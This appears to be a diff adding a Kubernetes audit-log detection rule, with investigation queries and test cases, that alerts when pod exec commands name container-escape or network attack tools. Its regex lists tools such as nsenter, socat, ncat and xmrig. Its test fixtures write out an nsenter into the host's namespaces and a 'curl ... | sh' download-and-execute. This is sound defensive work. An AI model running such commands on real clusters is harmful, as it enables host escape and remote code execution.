@@ -1,0 +1,92 @@
+id: k8s.pod.exec-attack-tool-command
+name: Exec command uses a container escape or network attack tool
+description: >
+  The exec command line names a tool that has little place in a production container: nsenter or
+  chroot to step into the host's namespaces, socat or ncat for relays and reverse shells, nmap for
+  scanning, a piped download into a shell, or a /dev/tcp redirection. These are the commands seen
+  right after a container compromise.
+severity: high
+status: active
+data_sources: ["k8s:audit", "aws:eksaudit"]
+query: |
+  _type=(k8s:audit aws:eksaudit) verb=create objectRef.resource=pods objectRef.subresource=exec
+  | eval command = urldecode(requestURI)
+  | where match(command, /command=[^&]*\b(nsenter|chroot|socat|ncat|nmap|masscan|xmrig|kubeletctl|peirates)\b|\/dev\/tcp\/|base64[ +]+(-d|--decode)|(curl|wget)[^&]*[|][ +]*(ba)?sh/i)
+window: 5m
+every: 1m
+group_by: [user.username, objectRef.name]
+dedup: 1h
+tags: [attack.execution, attack.t1059.004, attack.privilege-escalation, attack.t1611]
+alert:
+  title: "{{ user.username }} ran an attack tool through exec in {{ objectRef.namespace }}/{{
+    objectRef.name }}"
+  fields:
+    - {label: "User", value: "{{ user.username }}"}
+    - {label: "Namespace", value: "{{ objectRef.namespace }}"}
+    - {label: "Pod", value: "{{ objectRef.name }}"}
+    - {label: "Source IP", value: "{{ sourceIPs }}"}
+    - {label: "User agent", value: "{{ userAgent }}"}
+    - {label: "Command", value: "{{ command }}"}
+false_positives:
+  - "Network engineers running nmap or socat from a dedicated troubleshooting pod."
+  - "Authorised penetration tests."
+investigation:
+  - "Every exec, attach and port-forward into the same pod: _type=(k8s:audit aws:eksaudit)
+    objectRef.resource=pods objectRef.name=\"{{ objectRef.name }}\" objectRef.subresource=(exec
+    attach portforward ephemeralcontainers) | table _time, user.username, objectRef.subresource,
+    requestURI, responseStatus.code"
+  - "Everything this identity did in the cluster around the alert: _type=(k8s:audit aws:eksaudit)
+    user.username=\"{{ user.username }}\" | stats count() as requests by verb, objectRef.resource,
+    objectRef.namespace | sort -requests"
+  - "Other identities that used the same client address: _type=(k8s:audit aws:eksaudit) sourceIPs={{
+    sourceIPs }} | stats count() as requests, dc(objectRef.resource) as resources by user.username,
+    userAgent | sort -requests"
+references:
+  - "https://kubernetes.io/docs/tasks/debug/debug-application/get-shell-running-container/"
+  - "https://attack.mitre.org/techniques/T1059/004/"
+  - "https://attack.mitre.org/techniques/T1611/"
+author: Trailgrep
+license: Apache-2.0
+tests:
+  - name: "fires on nsenter into the host"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "k8s:audit", "kind": "Event",
+         "apiVersion": "audit.k8s.io/v1", "level": "Metadata", "stage": "ResponseComplete",
+         "requestURI": "/api/v1/namespaces/payments/pods/api-7c9d8b6f5-x2k4q/exec?command=nsenter&command=-t&command=1&command=-m&command=-u&command=-n&command=-i&command=sh",
+         "verb": "create", "user": {"username": "alice@example.com", "groups": ["developers",
+         "system:authenticated"]}, "sourceIPs": ["198.51.100.24"],
+         "userAgent": "kubectl/v1.31.2 (darwin/arm64) kubernetes/5864a46",
+         "objectRef": {"resource": "pods", "namespace": "payments", "name": "api-7c9d8b6f5-x2k4q",
+         "apiVersion": "v1", "subresource": "exec"}, "responseStatus": {"metadata": {},
+         "code": 101}, "requestReceivedTimestamp": "2026-12-20T10:07:00Z",
+         "annotations": {"authorization.k8s.io/decision": "allow"}}
+    expect: {alerts: 1}
+  - name: "fires on a download piped into a shell"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "k8s:audit", "kind": "Event",
+         "apiVersion": "audit.k8s.io/v1", "level": "Metadata", "stage": "ResponseComplete",
+         "requestURI": "/api/v1/namespaces/payments/pods/api-7c9d8b6f5-x2k4q/exec?command=sh&command=-c&command=curl+-s+http%3A%2F%2F203.0.113.80%2Fx.sh+%7C+sh",
+         "verb": "create", "user": {"username": "alice@example.com", "groups": ["developers",
+         "system:authenticated"]}, "sourceIPs": ["198.51.100.24"],
+         "userAgent": "kubectl/v1.31.2 (darwin/arm64) kubernetes/5864a46",
+         "objectRef": {"resource": "pods", "namespace": "payments", "name": "api-7c9d8b6f5-x2k4q",
+         "apiVersion": "v1", "subresource": "exec"}, "responseStatus": {"metadata": {},
+         "code": 101}, "requestReceivedTimestamp": "2026-12-20T10:07:00Z",
+         "annotations": {"authorization.k8s.io/decision": "allow"}}
+    expect: {alerts: 1}
+  - name: "quiet for a database client"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "k8s:audit", "kind": "Event",
+         "apiVersion": "audit.k8s.io/v1", "level": "Metadata", "stage": "ResponseComplete",
+         "requestURI": "/api/v1/namespaces/payments/pods/api-7c9d8b6f5-x2k4q/exec?command=psql&command=-c&command=select+1",
+         "verb": "create", "user": {"username": "alice@example.com", "groups": ["developers",
+         "system:authenticated"]}, "sourceIPs": ["198.51.100.24"],
+         "userAgent": "kubectl/v1.31.2 (darwin/arm64) kubernetes/5864a46",
+         "objectRef": {"resource": "pods", "namespace": "payments", "name": "api-7c9d8b6f5-x2k4q",
+         "apiVersion": "v1", "subresource": "exec"}, "responseStatus": {"metadata": {},
+         "code": 101}, "requestReceivedTimestamp": "2026-12-20T10:07:00Z",
+         "annotations": {"authorization.k8s.io/decision": "allow"}}
+    expect: {alerts: 0}
